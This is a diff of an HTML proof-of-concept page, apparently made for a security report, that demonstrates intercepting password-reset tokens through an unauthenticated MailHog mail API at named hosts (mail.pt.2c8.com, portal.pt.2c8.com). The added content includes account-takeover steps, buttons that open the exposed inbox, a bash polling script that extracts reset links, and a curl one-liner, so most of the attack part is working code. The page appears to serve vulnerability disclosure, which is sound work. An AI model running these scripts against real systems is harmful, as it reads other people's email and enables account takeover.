@@ -14,6 +14,7 @@ h1{color:#ff6600;font-size:22px;margin-bottom:4px}
 .status.polling{background:#1a1a00;border:1px solid #555500;color:#cccc00}
 .status.found{background:#001a00;border:1px solid #005500;color:#00cc00}
 .status.idle{background:#111;border:1px solid #333;color:#888}
+.status.error{background:#1a0000;border:1px solid #550000;color:#cc0000}
 .log{background:#0a0a0a;border:1px solid #222;padding:12px;font-size:12px;line-height:1.8;max-height:500px;overflow-y:auto;white-space:pre-wrap;word-break:break-all}
 .log .ts{color:#666}
 .log .ok{color:#00cc00}
@@ -24,44 +25,103 @@ h1{color:#ff6600;font-size:22px;margin-bottom:4px}
 .btn:hover{background:#ff8833}
 .btn.stop{background:#cc0000}
 .btn.stop:hover{background:#ff3333}
+.btn.open{background:#006699}
+.btn.open:hover{background:#0088cc}
 .controls{margin-bottom:16px}
 .desc{background:#1a1000;border:1px solid #332200;border-radius:4px;padding:12px;margin-bottom:16px;font-size:12px;color:#cc9966;line-height:1.6}
 .victim{background:#0a0a1a;border:1px solid #223;border-radius:4px;padding:12px;margin-bottom:16px}
 .victim summary{color:#6699cc;cursor:pointer;font-size:13px}
 .victim .steps{padding:10px 0 0 18px;font-size:12px;line-height:2;color:#99aacc}
 .victim .steps b{color:#ff6600}
+.code{background:#0a0a0a;border:1px solid #333;padding:12px;font-size:11px;line-height:1.6;overflow-x:auto;color:#88cc88;border-radius:4px;margin:8px 0}
+.copy-btn{background:#333;color:#ccc;border:1px solid #555;padding:4px 10px;font-size:11px;cursor:pointer;border-radius:3px;float:right;font-family:'Courier New',monospace}
+.copy-btn:hover{background:#555}
+.section{margin-bottom:24px}
 </style>
 </head>
 <body>
 
 <h1>Attacker Listener</h1>
-<p class="subtitle">Keep this page open. When the victim requests a password reset, the token will appear below.</p>
+<p class="subtitle">PoC: Password reset token interception via unauthenticated MailHog API</p>
 
 <div class="desc">
 <strong>Target:</strong> mail.pt.2c8.com (MailHog — unauthenticated)<br>
 <strong>Vulnerability:</strong> The test mail server exposes all captured emails via a public API without authentication.
-Any password-reset link, invitation, or verification code the platform sends can be read by an attacker in real time.
+Any password-reset link, invitation, or verification code the platform sends can be read by an attacker in real time.<br>
+<strong>Impact:</strong> Account takeover — an attacker intercepts the password-reset token before the victim and resets their password.
 </div>
 
-<details class="victim">
-<summary>How to reproduce (click to expand)</summary>
+<details class="victim" open>
+<summary>How to reproduce (click to collapse)</summary>
 <div class="steps">
-<b>1.</b> Attacker opens this page and clicks <b>Start Listening</b><br>
+<b>1.</b> Attacker opens the MailHog inbox (button below) or runs the monitoring script<br>
 <b>2.</b> Victim goes to <b>portal.pt.2c8.com</b> and clicks "Forgot password"<br>
 <b>3.</b> Victim enters their email address and submits<br>
-<b>4.</b> The password-reset email appears here within seconds<br>
+<b>4.</b> The password-reset email appears in MailHog within seconds<br>
 <b>5.</b> Attacker clicks the reset link before the victim — account taken over
 </div>
 </details>
 
-<div class="controls">
-<button class="btn" onclick="startPolling()">&#9654; Start Listening</button>
-<button class="btn stop" onclick="stopPolling()">&#9632; Stop</button>
-</div>
-
+<div class="section">
 <div class="panel">
-<div class="panel-title">Status</div>
-<div id="status" class="status idle">Idle — click Start Listening to begin</div>
+<div class="panel-title">Option 1 — Open MailHog directly (no authentication required)</div>
+<p style="font-size:12px;color:#999;margin-bottom:12px">The mail server has no login. Click to open the full inbox — all emails are visible.</p>
+<div class="controls">
+<button class="btn open" onclick="window.open('https://mail.pt.2c8.com','_blank')">Open MailHog Inbox</button>
+<button class="btn open" onclick="window.open('https://mail.pt.2c8.com/api/v2/messages?start=0&limit=50','_blank')">Open Raw API (JSON)</button>
+</div>
+</div>
 </div>
 
-<div class
+<div class="section">
+<div class="panel">
+<div class="panel-title">Option 2 — Automated monitoring script</div>
+<p style="font-size:12px;color:#999;margin-bottom:12px">Run this in a terminal. It polls the API every 5 seconds and prints new emails with any password-reset links.</p>
+<button class="copy-btn" onclick="copyScript()">Copy</button>
+<div class="code" id="script-block">#!/bin/bash
+# MailHog Token Interceptor — polls for password reset emails
+# Target: mail.pt.2c8.com (no authentication required)
+
+MAILHOG="https://mail.pt.2c8.com/api/v2/messages?start=0&amp;limit=50"
+SEEN=""
+echo -e "\033[1;33m[*] Monitoring MailHog for new emails...\033[0m"
+echo -e "\033[1;33m[*] Trigger a password reset on portal.pt.2c8.com\033[0m"
+echo ""
+
+while true; do
+  RESP=$(curl -s "$MAILHOG")
+  TOTAL=$(echo "$RESP" | python3 -c "import sys,json; print(json.load(sys.stdin)['total'])" 2>/dev/null)
+
+  if [ "$TOTAL" != "$SEEN" ] &amp;&amp; [ -n "$TOTAL" ]; then
+    SEEN="$TOTAL"
+    echo -e "\033[1;32m[+] $TOTAL email(s) found!\033[0m"
+    echo "$RESP" | python3 -c "
+import sys, json, re
+data = json.load(sys.stdin)
+for msg in data['items']:
+    subj = msg['Content']['Headers'].get('Subject',['(none)'])[0]
+    fr = msg['Raw']['From']
+    to = ', '.join(msg['Raw']['To'])
+    body = msg['Content']['Body']
+    print(f'  From:    {fr}')
+    print(f'  To:      {to}')
+    print(f'  Subject: {subj}')
+    urls = re.findall(r'https?://[^\s\r\n\"'\''<>]+', body)
+    if urls:
+        print(f'  \033[1;31m[!] ACTION LINKS:\033[0m')
+        for u in urls:
+            print(f'      -> {u}')
+    print()
+"
+  fi
+  sleep 5
+done</div>
+</div>
+</div>
+
+<div class="section">
+<div class="panel">
+<div class="panel-title">Option 3 — One-liner (check current emails now)</div>
+<button class="copy-btn" onclick="copyOneliner()">Copy</button>
+<div class="code" id="oneliner-block">curl -s 'https://mail.pt.2c8.com/api/v2/messages?start=0&amp;limit=50' | python3 -c "import sys,json,re;[print(f\"From: {m['Raw']['From']}\nTo: {', '.join(m['Raw']['To'])}\nSubject: {m['Content']['Headers'].get('Subject',['?'])[0]}\nLinks: {re.findall(r'https?://[^ ]+', m['Content']['Body'])}\n\") for m in json.load(sys.stdin)['items']]"</div>
+</div>
